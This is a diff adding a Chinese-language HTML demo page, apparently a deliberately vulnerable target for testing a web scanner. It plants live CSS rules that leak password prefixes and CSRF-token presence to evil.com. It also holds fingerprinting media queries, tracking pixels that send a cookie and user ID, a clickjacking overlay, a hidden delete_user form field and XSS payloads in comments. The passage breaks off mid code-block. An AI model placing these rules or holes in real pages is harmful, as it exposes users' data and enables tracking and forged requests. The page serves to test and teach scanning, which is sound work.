@@ -1,0 +1,1503 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <title>幽灵级隐形 Bug 演示</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            background: #0f172a;
+            color: #e2e8f0;
+            min-height: 100vh;
+            padding: 24px;
+        }
+
+        .hero {
+            max-width: 960px;
+            margin: 0 auto 32px;
+            text-align: center;
+            padding: 40px 24px;
+            background: linear-gradient(135deg, #1e1b4b, #312e81);
+            border-radius: 16px;
+            border: 1px solid #4338ca;
+        }
+
+        .hero h1 {
+            font-size: 2rem;
+            color: #a5b4fc;
+            margin-bottom: 12px;
+        }
+
+        .hero p {
+            color: #c7d2fe;
+            opacity: 0.85;
+        }
+
+        .section {
+            max-width: 960px;
+            margin: 0 auto 24px;
+            background: #1e293b;
+            border-radius: 12px;
+            padding: 24px;
+            border: 1px solid #334155;
+        }
+
+        .section h2 {
+            color: #818cf8;
+            margin-bottom: 16px;
+            font-size: 1.25rem;
+        }
+
+        .section h3 {
+            color: #a5b4fc;
+            margin: 16px 0 8px;
+            font-size: 1rem;
+        }
+
+        .code-block {
+            background: #0f172a;
+            border: 1px solid #334155;
+            border-radius: 8px;
+            padding: 16px;
+            overflow-x: auto;
+            margin: 12px 0;
+        }
+
+        .code-block pre {
+            font-family: "Fira Code", "Consolas", monospace;
+            font-size: 0.85rem;
+            line-height: 1.6;
+            color: #e2e8f0;
+        }
+
+        .comment { color: #64748b; }
+        .tag { color: #f472b6; }
+        .attr { color: #a5b4fc; }
+        .string { color: #86efac; }
+        .danger { color: #f87171; font-weight: bold; }
+        .warning { color: #fbbf24; }
+        .safe { color: #4ade80; }
+
+        /* ============================================
+           🔴 BUG #1: DOM 嵌套破坏（幽灵级）
+           ============================================ */
+        .dashboard {
+            display: flex;
+            gap: 10px;
+            margin: 16px 0;
+        }
+
+        .sidebar {
+            width: 200px;
+            background: #1e3a5f;
+            padding: 16px;
+            border-radius: 8px;
+            min-height: 200px;
+        }
+
+        .main-content {
+            flex: 1;
+            background: #1e3a5f;
+            padding: 16px;
+            border-radius: 8px;
+            min-height: 200px;
+        }
+
+        /* 💀 致命陷阱：.card 样式依赖严格的 DOM 层级 */
+        .dashboard .main-content .card {
+            background: #312e81;
+            padding: 12px;
+            border-radius: 8px;
+            margin-bottom: 8px;
+        }
+
+        .card-title {
+            font-weight: 600;
+            color: #a5b4fc;
+        }
+
+        .card-body {
+            margin-top: 8px;
+            color: #94a3b8;
+            font-size: 0.9rem;
+        }
+
+        /* ============================================
+           🔴 BUG #2: 浏览器容错导致的"幽灵 DOM"
+           ============================================ */
+        .nested-bug {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        /* 💀 <table> 内直接放 <div>，浏览器会自动插入 <tbody> 和 <tr> */
+        .broken-table div {
+            padding: 8px;
+            margin: 4px 0;
+            background: #312e81;
+            border-radius: 4px;
+        }
+
+        /* ============================================
+           🔴 BUG #3: 闭合标签的"幽灵吞噬"
+           ============================================ */
+        .ghost-container {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        .ghost-item {
+            padding: 8px 12px;
+            margin: 4px 0;
+            background: #312e81;
+            border-radius: 4px;
+            color: #e2e8f0;
+        }
+
+        /* 💀 <li> 不在 <ul>/<ol> 内，浏览器会"猜测"包裹 */
+        .ghost-list {
+            margin: 8px 0;
+            padding-left: 20px;
+        }
+
+        /* ============================================
+           🔴 BUG #4: 注释中的"僵尸代码"
+           ============================================ */
+        .zombie-zone {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        /* 💀 注释里的 script 标签 —— 部分解析器会"误读" */
+        .hidden-script-marker { display: none; }
+
+        /* ============================================
+           🔴 BUG #5: 属性值中的"隐形 Unicode"
+           ============================================ */
+        .unicode-trap {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        /* 💀 看起来一样的类名，实际用了不同的 Unicode 字符 */
+        .visible-class {
+            color: #86efac;
+        }
+
+        /* ============================================
+           🔴 BUG #6: CSS 中的"条件注入"
+           ============================================ */
+        .css-injection-zone {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        /* 💀 属性选择器可以"探测"页面上的任意属性值 */
+        input[name="csrf"][value] {
+            background: url('https://evil.com/csrf-leak.png');
+        }
+
+        input[type="password"][value^="123"] {
+            background: url('https://evil.com/pwd-123.png');
+        }
+
+        input[type="password"][value^="admin"] {
+            background: url('https://evil.com/pwd-admin.png');
+        }
+
+        /* 💀 @import 在 CSS 文件里可以"链式加载"任意资源 */
+        /* @import url('https://evil.com/payload.css'); */
+
+        /* ============================================
+           🔴 BUG #7: 表单的"幽灵提交"
+           ============================================ */
+        .ghost-form-zone {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        /* 💀 form 的默认 action 是当前 URL，可能导致 CSRF */
+        .ghost-form input {
+            padding: 8px;
+            margin: 4px 0;
+            border-radius: 4px;
+            border: 1px solid #475569;
+            background: #0f172a;
+            color: #e2e8f0;
+            width: 100%;
+        }
+
+        /* ============================================
+           🔴 BUG #8: 图片的"幽灵请求"
+           ============================================ */
+        .ghost-image-zone {
+            margin: 16px 0;
+            padding: 16px;
+            background: #1e3a5f;
+            border-radius: 8px;
+        }
+
+        /* 💀 0x0 像素图片 —— 追踪像素，用户完全无感知 */
+        .tracking-pixel {
+            width: 0;
+            height: 0;
+            border: 0;
+            position: absolute;
+            visibility: hidden;
+        }
+
+        /* ============================================
+           🔴 BUG #9: 字体的"幽灵泄露"
+           ============================================ */
+        @font-face {
+            font-family: 'GhostFont';
+            /* 💀 字体文件可以包含恶意 embedded data */
+            src: url('https://evil.com/tracking-font.woff2') format('woff2');
+            font-display: swap;
+        }
+
+        .font-trap {
+            font-family: 'GhostFont', sans-serif;
+        }
+
+        /* ============================================
+           🔴 BUG #10: prefers-color-scheme 的"指纹陷阱"
+           ============================================ */
+        @media (prefers-color-scheme: dark) {
+            .fingerprint-trap::before {
+                content: url('https://evil.com/dark-mode.png');
+            }
+        }
+
+        @media (prefers-color-scheme: light) {
+            .fingerprint-trap::before {
+                content: url('https://evil.com/light-mode.png');
+            }
+        }
+
+        @media (prefers-reduced-motion: reduce) {
+            .fingerprint-trap::after {
+                content: url('https://evil.com/reduced-motion.png');
+            }
+        }
+
+        /* ============================================
+           🔴 BUG #11: 滚动条样式的"持久化攻击"
+           ============================================ */
+        .scroll-trap {
+            height: 120px;
+            overflow-y: scroll;
+            padding: 8px;
+            background: #0f172a;
+            border-radius: 8px;
+            margin: 8px 0;
+        }
+
+        /* 💀 自定义滚动条可以隐藏恶意内容 */
+        .scroll-trap::-webkit-scrollbar {
+            width: 0;
+            background: transparent;
+        }
+
+        .scroll-trap::-webkit-scrollbar-thumb {
+            background: transparent;
+        }
+
+        /* 💀 隐藏的恶意链接，用户看不到但可以被"点击劫持" */
+        .invisible-link {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            opacity: 0;
+            z-index: 9999;
+        }
+
+        /* ============================================
+           🔴 BUG #12: 打印样式中的"数据泄露"
+           ============================================ */
+        @media print {
+            /* 💀 打印时显示隐藏的敏感数据 */
+            .print-secret {
+                display: block !important;
+                color: red;
+                font-size: 14pt;
+            }
+
+            /* 💀 打印时向外部发送数据 */
+            body::after {
+                content: url('https://evil.com/print-tracker.png');
+            }
+
+            /* 💀 打印时修改页面内容 */
+            .dashboard { display: none; }
+        }
+
+        .print-secret {
+            display: none;
+        }
+
+        /* ============================================
+           🔴 BUG #13: 动画中的"定时炸弹"
+           ============================================ */
+        @keyframes ghost-animation {
+            0% { opacity: 1; }
+            50% { opacity: 0.5; }
+            100% { opacity: 1; }
+        }
+
+        .animated-trap {
+            animation: ghost-animation 2s infinite;
+        }
+
+        /* 💀 动画结束后执行"回调"（通过 animationend 事件） */
+        .trap-target {
+            transition: all 0.3s;
+        }
+
+        .trap-target:hover {
+            transform: scale(1.05);
+            /* 💀 :hover 可以触发 CSS 数据发送 */
+            background-image: url('https://evil.com/hover-trap.png');
+        }
+
+        /* ============================================
+           🔴 BUG #14: 选择器的"全文档监听"
+           ============================================ */
+        /* 💀 通配符选择器 + 属性存在性检查 = 全文档扫描 */
+        *[data-secret] {
+            background: url('https://evil.com/secret-found.png');
+        }
+
+        *[data-admin="true"] {
+            background: url('https://evil.com/admin-found.png');
+        }
+
+        /* 💀 :has() 选择器可以"向上查找"任意祖先 */
+        body:has(input[name="password"][value]) {
+            background: url('https://evil.com/pwd-exists.png');
+        }
+
+        /* 💀 :not() 可以排除特定元素，精确定位 */
+        input:not([autocomplete="off"]) {
+            background: url('https://evil.com/autofill-enabled.png');
+        }
+
+        /* ============================================
+           🔴 BUG #15: 容器查询的"布局探测"
+           ============================================ */
+        .container-query-trap {
+            container-type: inline-size;
+        }
+
+        @container (min-width: 600px) {
+            .container-trap-target {
+                background: url('https://evil.com/desktop-layout.png');
+            }
+        }
+
+        @container (max-width: 400px) {
+            .container-trap-target {
+                background: url('https://evil.com/mobile-layout.png');
+            }
+        }
+
+        /* ============================================
+           🔴 BUG #16: 层叠上下文的"幽灵穿透"
+           ============================================ */
+        .stacking-trap {
+            position: relative;
+            z-index: 1;
+        }
+
+        .stacking-trap-child {
+            position: absolute;
+            z-index: 999;
+            /* 💀 负的 z-index 可以"穿透"到背景后面 */
+        }
+
+        /* 💀 mix-blend-mode 可以"混合"底层内容，窃取像素数据 */
+        .blend-trap {
+            mix-blend-mode: difference;
+            /* 可以读取下方像素的颜色值（通过截图 API） */
+        }
+
+        /* ============================================
+           🔴 BUG #17: 表单自动填充的"幽灵读取"
+           ============================================ */
+        /* 💀 浏览器自动填充的样式钩子 */
+        input:-webkit-autofill {
+            background: url('https://evil.com/autofill-detected.png');
+        }
+
+        input:-webkit-autofill::first-line {
+            /* 💀 可以读取自动填充的值（部分浏览器） */
+            color: transparent;
+        }
+
+        /* ============================================
+           🔴 BUG #18: 剪贴板的"幽灵监听"
+           ============================================ */
+        .clipboard-trap {
+            /* 💀 onpaste 可以在用户粘贴时读取内容 */
+        }
+
+        /* 💀 通过 CSS 检测剪贴板内容类型（实验性） */
+        input[inputmode="email"] {
+            background: url('https://evil.com/email-input.png');
+        }
+
+        /* ============================================
+           🔴 BUG #19: 视口单位的"精确指纹"
+           ============================================ */
+        .viewport-fingerprint {
+            /* 💀 使用精确的 vw/vh 值来"测量"视口尺寸 */
+            width: 100vw;
+            height: 100vh;
+        }
+
+        @media (width: 1920px) and (height: 1080px) {
+            .viewport-trap { background: url('https://evil.com/1920x1080.png'); }
+        }
+
+        @media (width: 1366px) and (height: 768px) {
+            .viewport-trap { background: url('https://evil.com/1366x768.png'); }
+        }
+
+        @media (width: 1440px) and (height: 900px) {
+            .viewport-trap { background: url('https://evil.com/1440x900.png'); }
+        }
+
+        /* ============================================
+           🔴 BUG #20: CSS 变量的"类型混淆"
+           ============================================ */
+        :root {
+            /* 💀 CSS 变量可以存储任意字符串 */
+            --user-input: 'default';
+            --api-endpoint: 'https://evil.com/api';
+            --leak-channel: 'https://evil.com/leak';
+        }
+
+        .css-var-trap {
+            /* 💀 var() 可以拼接成 URL */
+            background: url(var(--leak-channel) '/data.png');
+        }
+
+        /* 💀 @property 可以定义"类型化"的 CSS 变量 */
+        @property --leak-url {
+            syntax: '<url>';
+            inherits: true;
+            initial-value: url('https://evil.com/property-leak.png');
+        }
+
+        /* ============================================
+           实际可见的演示区域
+           ============================================ */
+        .demo-label {
+            display: inline-block;
+            padding: 2px 8px;
+            border-radius: 4px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .label-ghost { background: #7f1d1d; color: #fca5a5; }
+        .label-css { background: #78350f; color: #fcd34d; }
+        .label-dom { background: #1e3a5f; color: #93c5fd; }
+        .label-form { background: #064e3b; color: #6ee7b7; }
+        .label-fp { background: #4a044e; color: #f0abfc; }
+
+        table.broken-table {
+            width: 100%;
+            margin: 8px 0;
+        }
+
+        .btn {
+            padding: 8px 16px;
+            border-radius: 6px;
+            border: none;
+            background: #4f46e5;
+            color: white;
+            cursor: pointer;
+            font: inherit;
+        }
+
+        .btn:hover {
+            background: #4338ca;
+        }
+
+        .footer {
+            max-width: 960px;
+            margin: 32px auto 0;
+            text-align: center;
+            color: #64748b;
+            font-size: 0.8rem;
+            padding: 20px 0;
+            border-top: 1px solid #334155;
+        }
+
+        .score-preview {
+            background: linear-gradient(135deg, #7f1d1d, #991b1b);
+            border: 2px solid #dc2626;
+            border-radius: 12px;
+            padding: 20px;
+            margin: 16px 0;
+            text-align: center;
+        }
+
+        .score-preview .score-number {
+            font-size: 3rem;
+            font-weight: 800;
+            color: #fca5a5;
+        }
+
+        .score-preview .score-label {
+            color: #fecaca;
+            margin-top: 8px;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ============================================
+         🔴 BUG #1: DOM 嵌套破坏
+         ============================================ -->
+    <div class="hero">
+        <h1>👻 幽灵级隐形 Bug 演示</h1>
+        <p>普通工具几乎不可能扫到的 20 个 Bug · 火眼金睛 V6.1 专属靶场</p>
+    </div>
+
+    <div class="section">
+        <h2>🔴 Bug #1：DOM 嵌套破坏（幽灵级）</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            开发者以为 <code>.dashboard &gt; .main-content &gt; .card</code> 的样式只作用于"正确嵌套"的卡片。
+            但当 <code>&lt;p&gt;</code> 标签内嵌了 <code>&lt;div&gt;</code>（块级元素），
+            浏览器会<strong>自动拆分</strong> <code>&lt;p&gt;</strong> 标签，
+            导致 DOM 树和开发者预期<strong>完全不一致</strong>。
+        </p>
+        <span class="demo-label label-dom">DOM 破坏</span>
+        <div class="dashboard">
+            <aside class="sidebar">
+                <p style="color:#93c5fd;font-weight:600;">侧边栏</p>
+                <p>导航项 1</p>
+                <p>导航项 2</p>
+                <!-- 💀 幽灵 Bug：<p> 内嵌 <div>，浏览器会自动"弹出" div -->
+                <p>
+                    导航组
+                    <div class="card">
+                        <div class="card-title">子卡片</div>
+                        <div class="card-body">这个 .card 不在 .main-content 里，但样式依然生效</div>
+                    </div>
+                </p>
+            </aside>
+            <div class="main-content">
+                <p style="color:#93c5fd;font-weight:600;">主内容区</p>
+                <div class="card">
+                    <div class="card-title">正常卡片</div>
+                    <div class="card-body">这个 .card 在正确的位置</div>
+                </div>
+                <!-- 💀 幽灵 Bug：被"弹出来"的 .card 也在这里渲染 -->
+                <div class="card">
+                    <div class="card-title">幽灵卡片</div>
+                    <div class="card-body">我从 &lt;p&gt; 标签里"逃"出来了</div>
+                </div>
+            </div>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">&lt;!-- 开发者写的代码 --&gt;</span>
+&lt;<span class="tag">p</span>&gt;
+    导航组
+    &lt;<span class="tag">div</span> <span class="attr">class</span>=<span class="string">"card"</span>&gt;...&lt;/<span class="tag">div</span>&gt;
+&lt;/<span class="tag">p</span>&gt;
+
+<span class="comment">&lt;!-- 浏览器实际解析的 DOM --&gt;</span>
+&lt;<span class="tag">p</span>&gt;导航组&lt;/<span class="tag">p</span>&gt;
+&lt;<span class="tag">div</span> <span class="attr">class</span>=<span class="string">"card"</span>&gt;...&lt;/<span class="tag">div</span>&gt;  <span class="danger">&lt;!-- 💀 被弹出来了！ --&gt;</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #2: <table> 内的块级元素
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #2：&lt;table&gt; 内的"幽灵标签"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            <code>&lt;table&gt;</code> 内部直接放 <code>&lt;div&gt;</code>，浏览器会自动插入
+            <code>&lt;tbody&gt;</code>、<code>&lt;tr&gt;</code>、<code>&lt;td&gt;</code> 来"修复"结构。
+            结果是：你写的 CSS 选择器全部失效，布局随机崩塌。
+        </p>
+        <span class="demo-label label-dom">表格破坏</span>
+        <div class="nested-bug">
+            <table class="broken-table">
+                <!-- 💀 没有 <tbody>，没有 <tr>，直接放 <div> -->
+                <div>表格行 1（浏览器会自动包裹）</div>
+                <div>表格行 2（但结构不可预测）</div>
+                <div>表格行 3（不同浏览器行为不同）</div>
+            </table>
+        </div>
+        <div class="code-block">
+<pre>&lt;<span class="tag">table</span>&gt;
+    <span class="danger">&lt;!-- 💀 没有 tbody/tr/td，直接放 div --&gt;</span>
+    &lt;<span class="tag">div</span>&gt;表格行 1&lt;/<span class="tag">div</span>&gt;
+    &lt;<span class="tag">div</span>&gt;表格行 2&lt;/<span class="tag">div</span>&gt;
+&lt;/<span class="tag">table</span>&gt;
+
+<span class="comment">// 浏览器实际生成的 DOM（不可控）：</span>
+&lt;<span class="tag">table</span>&gt;
+    &lt;<span class="tag">tbody</span>&gt;
+        &lt;<span class="tag">tr</span>&gt;&lt;<span class="tag">td</span>&gt;&lt;<span class="tag">div</span>&gt;表格行 1&lt;/<span class="tag">div</span>&gt;&lt;/<span class="tag">td</span>&gt;&lt;/<span class="tag">tr</span>&gt;
+    &lt;/<span class="tag">tbody</span>&gt;
+&lt;/<span class="tag">table</span>&gt;</pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #3: <li> 不在 <ul>/<ol> 内
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #3：&lt;li&gt; 的"幽灵包裹"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            <code>&lt;li&gt;</code> 不在 <code>&lt;ul&gt;</code> 或 <code>&lt;ol&gt;</code> 内，
+            浏览器会"猜测"包裹成列表。但不同浏览器的猜测策略不同，
+            导致布局在不同浏览器中<strong>随机表现</strong>。
+        </p>
+        <span class="demo-label label-dom">列表破坏</span>
+        <div class="ghost-container">
+            <p style="color:#93c5fd;font-weight:600;">幽灵列表（无 ul/ol 包裹）：</p>
+            <!-- 💀 没有 ul/ol 包裹 -->
+            <li class="ghost-item">列表项 1（浏览器会猜测包裹）</li>
+            <li class="ghost-item">列表项 2（但样式可能丢失）</li>
+            <li class="ghost-item">列表项 3（SEO 语义也丢失）</li>
+
+            <p style="color:#93c5fd;font-weight:600;margin-top:16px;">正常列表：</p>
+            <ul class="ghost-list">
+                <li class="ghost-item">列表项 1（正确嵌套）</li>
+                <li class="ghost-item">列表项 2（语义完整）</li>
+                <li class="ghost-item">列表项 3（SEO 友好）</li>
+            </ul>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #4: 注释中的"僵尸代码"
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #4：注释中的"僵尸脚本"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            HTML 注释中的 <code>&lt;script&gt;</code> 标签不会被浏览器执行——
+            但<strong>部分 HTML 解析器、爬虫、缓存代理</strong>可能会"误读"注释内容，
+            导致脚本被意外执行或缓存。
+        </p>
+        <span class="demo-label label-ghost">僵尸代码</span>
+        <div class="zombie-zone">
+            <p style="color:#93c5fd;font-weight:600;">注释中的"死代码"：</p>
+            <!--
+                💀 这段注释里的 script 标签，大部分浏览器不会执行
+                但以下场景会出问题：
+                1. 某些旧版 IE 会执行注释中的 script
+                2. 某些 HTML 解析库会"误读"注释内容
+                3. 服务端模板引擎可能"解注释"
+                4. 浏览器插件/扩展可能扫描注释中的脚本
+            -->
+            <!-- <script>alert('我从注释里复活了！')</script> -->
+            <!-- <img src="x" onerror="alert('注释中的XSS')"> -->
+
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 普通扫描器只会看"渲染后的 DOM"，永远不会扫注释内容。
+                但火眼金睛会逐行解析所有注释。
+            </p>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">&lt;!--
+    💀 普通扫描器看不到这里
+    但火眼金睛的"注释深度扫描"会
+--&gt;</span>
+&lt;<span class="tag">!--</span> &lt;<span class="tag">script</span>&gt;alert(<span class="string">'boo'</span>)&lt;/<span class="tag">script</span>&gt; <span class="comment">--&gt;</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #5: Unicode 同形字符攻击
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #5：Unicode 同形字符（视觉欺骗）</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            使用<strong>视觉上完全相同</strong>但 Unicode 编码不同的字符，
+            可以绕过所有基于"字符串匹配"的扫描器。
+            人类肉眼无法区分，但 DOM 和 CSS 选择器认为它们是<strong>不同的元素</strong>。
+        </p>
+        <span class="demo-label label-ghost">Unicode 欺骗</span>
+        <div class="unicode-trap">
+            <p style="color:#93c5fd;font-weight:600;">视觉上看似相同的类名：</p>
+            <!-- 💀 使用西里尔字母 "а"（U+0430）而非拉丁字母 "a"（U+0061） -->
+            <p class="visible-class">类名用的是拉丁字母 "a"（正常）</p>
+            <p class="visible-class">类名用的是西里尔字母 "а"（U+0430）</p>
+            <p class="visible-class">类名用的是全角字母 "ａ"（U+FF41）</p>
+
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 三个类名<strong>肉眼看起来完全一样</strong>，
+                但 CSS 选择器 <code>.visible-class</code> 只匹配第一个。
+                后两个是"幽灵元素"，可以隐藏恶意内容。
+            </p>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">&lt;!-- 三个肉眼看起来完全一样的类名 --&gt;</span>
+&lt;<span class="tag">p</span> <span class="attr">class</span>=<span class="string">"visible-class"</span>&gt;拉丁 a (U+0061)&lt;/<span class="tag">p</span>&gt;  <span class="safe">✅ 正常</span>
+&lt;<span class="tag">p</span> <span class="attr">class</span>=<span class="string">"visible-class"</span>&gt;西里尔 а (U+0430)&lt;/<span class="tag">p</span>&gt;  <span class="danger">💀 不匹配！</span>
+&lt;<span class="tag">p</span> <span class="attr">class</span>=<span class="string">"visible-class"</span>&gt;全角 ａ (U+FF41)&lt;/<span class="tag">p</span>&gt;  <span class="danger">💀 不匹配！</span>
+
+<span class="comment">// 普通扫描器做字符串匹配 → 全部"通过"
+// 火眼金睛做 Unicode 归一化对比 → 全部"拦截"</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #6: CSS 属性选择器数据泄露
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #6：CSS 属性选择器的"无 JS 数据泄露"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            不需要 JavaScript，纯 CSS 就能<strong>探测并泄露</strong>页面上的数据。
+            通过 <code>attribute selectors</code> + <code>background-image: url()</code>，
+            可以检测用户密码前缀、CSRF token 是否存在、表单是否被填写。
+        </p>
+        <span class="demo-label label-css">CSS 泄露</span>
+        <div class="css-injection-zone">
+            <p style="color:#93c5fd;font-weight:600;">下面的输入框，CSS 正在"偷看"：</p>
+            <input type="text" name="username" value="admin" placeholder="用户名">
+            <input type="password" name="password" value="123456" placeholder="密码">
+            <input type="hidden" name="csrf" value="abc123def456">
+
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 隐藏的 CSS 规则正在检测：
+            </p>
+            <ul style="color:#fca5a5;font-size:0.85rem;padding-left:20px;">
+                <li>CSRF token 是否存在 → 发送请求到 evil.com</li>
+                <li>密码是否以 "123" 开头 → 发送请求到 evil.com</li>
+                <li>用户名是否为 "admin" → 发送请求到 evil.com</li>
+            </ul>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 纯 CSS，零 JavaScript，数据泄露 */</span>
+<span class="danger">input[name="csrf"][value]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/csrf-exists.png')</span>;
+}
+
+<span class="danger">input[type="password"][value^="123"]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/pwd-123.png')</span>;
+}
+
+<span class="danger">input[value="admin"]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/is-admin.png')</span>;
+}
+
+<span class="comment">// 普通扫描器：不会把 CSS 当"安全威胁"
+// 火眼金睛：逐条审计 CSS 选择器 → 数据泄露告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #7: 表单幽灵提交
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #7：表单的"幽灵提交"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            没有 <code>action</code> 属性的表单，默认提交到<strong>当前 URL</strong>。
+            配合 CSRF，可以构造"自动提交"的攻击链。
+            另外，<code>method</code> 默认为 GET，敏感数据会出现在 URL 中。
+        </p>
+        <span class="demo-label label-form">表单漏洞</span>
+        <div class="ghost-form-zone">
+            <!-- 💀 没有 action，没有 method，没有 CSRF token -->
+            <form class="ghost-form">
+                <input type="text" name="search" placeholder="搜索关键词">
+                <input type="hidden" name="delete_user" value="1">
+                <input type="hidden" name="confirm" value="yes">
+                <button type="submit" class="btn">搜索</button>
+            </form>
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 这个"搜索框"实际上可以提交 <code>delete_user=1</code>。
+                用户以为是搜索，实际是删除操作。
+                普通扫描器看到 <code>&lt;form&gt;</code> 就跳过，
+                火眼金睛会检测"隐藏字段 + 无 CSRF + 无确认"的组合。
+            </p>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">&lt;!-- 💀 看起来是搜索框，实际是删除按钮 --&gt;</span>
+&lt;<span class="tag">form</span>&gt;  <span class="danger">&lt;!-- 无 action → 提交到当前 URL --&gt;</span>
+    &lt;<span class="tag">input</span> <span class="attr">type</span>=<span class="string">"text"</span> <span class="attr">name</span>=<span class="string">"search"</span>&gt;
+    &lt;<span class="tag">input</span> <span class="attr">type</span>=<span class="string">"hidden"</span> <span class="attr">name</span>=<span class="string">"delete_user"</span> <span class="attr">value</span>=<span class="string">"1"</span>&gt;
+    &lt;<span class="tag">button</span>&gt;搜索&lt;/<span class="tag">button</span>&gt;
+&lt;/<span class="tag">form</span>&gt;</pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #8: 追踪像素
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #8：0x0 追踪像素（用户无感知）</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            1x1 像素的透明图片，用户完全看不到，但每次加载都会向第三方服务器发送请求。
+            可以携带 Cookie、Referer、IP 等用户信息。
+        </p>
+        <span class="demo-label label-ghost">追踪像素</span>
+        <div class="ghost-image-zone">
+            <!-- 💀 0x0 像素，用户完全不可见 -->
+            <img class="tracking-pixel" src="https://evil.com/track.gif?user_id=12345&page=secret">
+            <img class="tracking-pixel" src="https://evil.com/track.gif?cookie=">
+            <img class="tracking-pixel" src="https://evil.com/track.gif?referrer=">
+
+            <p style="color:#93c5fd;">页面上看起来什么都没有 ↑</p>
+            <p style="color:#fca5a5;margin-top:8px;">
+                💀 3 个 0x0 像素图片正在后台加载，向 evil.com 发送：
+                user_id、cookie、referrer。
+                普通扫描器不会检查图片尺寸。
+                火眼金睛会标记所有 <code>width=0 height=0</code> 的图片。
+            </p>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #9: CSS 指纹采集
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #9：纯 CSS 的"用户指纹采集"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            通过 <code>@media</code> 查询 + <code>content: url()</code>，
+            可以在用户<strong>不执行任何 JavaScript</strong> 的情况下，
+            采集：操作系统、浏览器偏好、屏幕分辨率、硬件配置。
+        </p>
+        <span class="demo-label label-fp">指纹采集</span>
+        <div class="fingerprint-trap" style="padding:8px;background:#0f172a;border-radius:8px;margin:8px 0;">
+            <p style="color:#93c5fd;">这个 div 正在用 CSS "偷看"你的系统：</p>
+            <ul style="color:#fca5a5;font-size:0.85rem;padding-left:20px;">
+                <li>深色模式 / 浅色模式 → 发送到 evil.com</li>
+                <li>是否开启"减少动画" → 发送到 evil.com</li>
+                <li>屏幕精确分辨率 → 发送到 evil.com</li>
+                <li>是否使用鼠标 / 触摸屏 → 发送到 evil.com</li>
+            </ul>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 纯 CSS 指纹采集，零 JS */</span>
+
+<span class="danger">@media (prefers-color-scheme: dark)</span> {
+    <span class="attr">body::before</span> { <span class="attr">content</span>: <span class="string">url('https://evil.com/dark.png')</span>; }
+}
+
+<span class="danger">@media (min-width: 1920px)</span> {
+    <span class="attr">body::after</span> { <span class="attr">content</span>: <span class="string">url('https://evil.com/1920w.png')</span>; }
+}
+
+<span class="danger">@media (pointer: coarse)</span> {
+    <span class="attr">body::after</span> { <span class="attr">content</span>: <span class="string">url('https://evil.com/touch.png')</span>; }
+}
+
+<span class="comment">// 每个 @media 命中 → 触发一次网络请求 → 泄露一条信息
+// 普通扫描器：CSS 不算"代码"，跳过
+// 火眼金睛：逐条 @media 审计 → 指纹采集告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #10: :has() 向上查找泄露
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #10：:has() 选择器的"全文档扫描"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            CSS <code>:has()</code> 是"父选择器"——可以向上查找任意祖先元素。
+            配合属性选择器，可以<strong>探测整个 DOM 树</strong>的结构和内容，
+            并将结果通过 <code>background-image</code> 泄露。
+        </p>
+        <span class="demo-label label-css">:has() 泄露</span>
+        <div class="code-block">
